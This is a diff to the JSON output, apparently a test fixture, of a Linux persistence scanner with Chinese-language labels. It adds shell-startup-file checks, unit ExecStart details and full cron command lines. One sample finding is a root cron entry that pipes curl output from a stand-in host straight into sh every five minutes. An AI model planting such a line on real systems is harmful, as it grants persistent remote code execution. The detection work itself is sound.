@@ -11,9 +11,12 @@
     "只读 /etc/systemd/system 与包目录，不调用 systemctl",
     "不判断单元现在是否 active/失败 —— 那是 service 题",
     "已启用单元的时间来自 .wants 链接（启用时刻），不是单元文件内容的 mtime",
-    "定时任务只报程序（首个绝对路径），不报整行命令",
-    "非 root 读不到用户 crontab（/var/spool/cron*），那部分会记成 denied",
-    "只覆盖 ld.so.preload / rc.local / profile.d；shell rc 文件（~/.bashrc）未枚举"
+    "ExecStart / ExecStartPre 只读单元文件本身，不展开 drop-in",
+    "定时任务给出完整命令行（已过脱敏策略）；program 仍取首个绝对路径",
+    "非 root 读不到用户 crontab（/var/spool/cron*；可给 agentd CAP_DAC_READ_SEARCH 或只读 ACL）",
+    "只枚举 /etc/passwd 中可登录账号家目录下的 6 个 shell rc 文件与 /etc/bash.bashrc、/etc/profile",
+    "只回传元数据与 sha256，不回传文件正文",
+    "hooks 只覆盖 ld.so.preload / rc.local / profile.d；shell rc 文件见 persistence.shell_rc"
   ],
   "findings": [
     {
@@ -26,7 +29,7 @@
         {
           "label": "zz-backup.service",
           "value": "multi-user.target",
-          "note": "本地单元文件；由 multi-user.target 启用",
+          "note": "本地单元文件（非包管理）；由 multi-user.target 启用；ExecStart=/bin/true",
           "source": "/etc/systemd/system/multi-user.target.wants/zz-backup.service",
           "mtime": "2026-12-06T09:00:00Z",
           "ctime": "2026-12-06T09:00:00Z"
@@ -34,7 +37,7 @@
         {
           "label": "ssh.service",
           "value": "multi-user.target",
-          "note": "打包单元；由 multi-user.target 启用",
+          "note": "打包单元；由 multi-user.target 启用；ExecStart=/usr/sbin/sshd -D",
           "source": "/etc/systemd/system/multi-user.target.wants/ssh.service",
           "mtime": "2026-10-01T00:00:00Z",
           "ctime": "2026-10-01T00:00:00Z"
@@ -59,7 +62,7 @@
       "rows": [
         {
           "label": "/usr/bin/curl",
-          "value": "/etc/cron.d/zz-backup",
+          "value": "*/5 * * * * root /usr/bin/curl -fsSL http://example.invalid/a.sh | sh",
           "note": "下载并执行",
           "source": "/etc/cron.d/zz-backup",
           "mtime": "2026-12-07T08:00:00Z",
@@ -75,6 +78,32 @@
         }
       ],
       "coverage": { "checked": 12, "denied": 0, "skipped": 0 }
+    },
+    {
+      "id": "persistence.shell_rc",
+      "status": "warn",
+      "title": "近 7 天有 shell 启动文件变更",
+      "detail": "shell 启动文件 2 项；近 7 天有变更 1 项",
+      "hint": "新增/改动的 shell 启动文件会在下次登录时执行：确认是否来自安装包或运维",
+      "rows": [
+        {
+          "label": "/home/alice/.bashrc",
+          "value": "sha256:0f1e2d3c4b5a69788796a5b4c3d2e1f00f1e2d3c4b5a69788796a5b4c3d2e1f0",
+          "note": "属主 alice(1000) · 权限 0644 · 132 字节 · 2 天前有变更",
+          "source": "/home/alice/.bashrc",
+          "mtime": "2026-12-08T10:00:00Z",
+          "ctime": "2026-12-08T10:00:00Z"
+        },
+        {
+          "label": "/etc/profile",
+          "value": "sha256:9a8b7c6d5e4f30211223344556677889900aabbccddeeff0011223344556677",
+          "note": "属主 root(0) · 权限 0644 · 575 字节",
+          "source": "/etc/profile",
+          "mtime": "2026-08-01T00:00:00Z",
+          "ctime": "2026-08-01T00:00:00Z"
+        }
+      ],
+      "coverage": { "checked": 3, "denied": 0, "skipped": 0 }
     },
     {
       "id": "persistence.hooks",
@@ -106,7 +135,7 @@
       "id": "persistence.recent",
       "status": "warn",
       "title": "近 7 天有新增持久化项",
-      "detail": "近 7 天新增/变更 2 项",
+      "detail": "近 7 天新增/变更 3 项",
       "hint": null,
       "rows": [
         {
@@ -124,11 +153,19 @@
           "source": "/etc/systemd/system/multi-user.target.wants/zz-backup.service",
           "mtime": "2026-12-06T09:00:00Z",
           "ctime": "2026-12-06T09:00:00Z"
+        },
+        {
+          "label": "/home/alice/.bashrc",
+          "value": "2 天前",
+          "note": "shell_rc",
+          "source": "/home/alice/.bashrc",
+          "mtime": "2026-12-08T10:00:00Z",
+          "ctime": "2026-12-08T10:00:00Z"
         }
       ],
       "coverage": { "checked": 0, "denied": 0, "skipped": 0 }
     }
   ],
-  "summary": { "ok": 1, "warn": 3, "fail": 0, "unknown": 0, "overall": "warn" },
-  "verdict": "1 项正常 / 3 项警告 / 0 项失败 / 0 项无法判定"
+  "summary": { "ok": 1, "warn": 4, "fail": 0, "unknown": 0, "overall": "warn" },
+  "verdict": "1 项正常 / 4 项警告 / 0 项失败 / 0 项无法判定"
 }
